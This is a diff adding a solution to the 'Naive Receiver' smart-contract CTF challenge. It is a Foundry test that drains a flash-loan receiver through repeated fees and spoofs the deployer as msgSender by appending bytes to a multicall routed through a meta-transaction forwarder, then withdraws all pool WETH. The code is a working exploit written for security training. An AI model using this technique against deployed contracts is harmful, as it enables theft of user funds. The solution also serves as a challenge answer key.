@@ -77,7 +77,47 @@ contract NaiveReceiverChallenge is Test {
      * CODE YOUR SOLUTION HERE
      */
     function test_naiveReceiver() public checkSolvedByPlayer {
-        
+        // Build sub-calls for multicall
+        bytes[] memory calls = new bytes[](11);
+
+        // 10 flashloans to drain the receiver's balance via fees
+        for (uint256 i = 0; i < 10; i++) {
+            calls[i] = abi.encodeCall(pool.flashLoan, (receiver, address(weth), 0, ""));
+        }
+
+        // Withdraw all pool WETH, spoofing msgSender as deployer by appending 20 bytes
+        calls[10] = abi.encodePacked(
+            abi.encodeCall(pool.withdraw, (WETH_IN_POOL + WETH_IN_RECEIVER, payable(recovery))),
+            deployer
+        );
+
+        // Wrap multicall call as forwarder request data
+        bytes memory multicallData = abi.encodeCall(pool.multicall, (calls));
+
+        // Build signed forwarder request
+        BasicForwarder.Request memory request = BasicForwarder.Request({
+            from: player,
+            target: address(pool),
+            value: 0,
+            gas: 1_000_000,
+            nonce: forwarder.nonces(player),
+            data: multicallData,
+            deadline: block.timestamp + 1 hours
+        });
+
+        bytes32 digest = keccak256(
+            abi.encodePacked("\x19\x01", forwarder.domainSeparator(), forwarder.getDataHash(request))
+        );
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(playerPk, digest);
+        bytes memory signature = abi.encodePacked(r, s, v);
+
+        // Single transaction from player
+        forwarder.execute(request, signature);
+
+        // Sanity checks
+        assertEq(weth.balanceOf(address(receiver)), 0);
+        assertEq(weth.balanceOf(address(pool)), 0);
+        assertEq(weth.balanceOf(recovery), WETH_IN_POOL + WETH_IN_RECEIVER);
     }
 
     /**
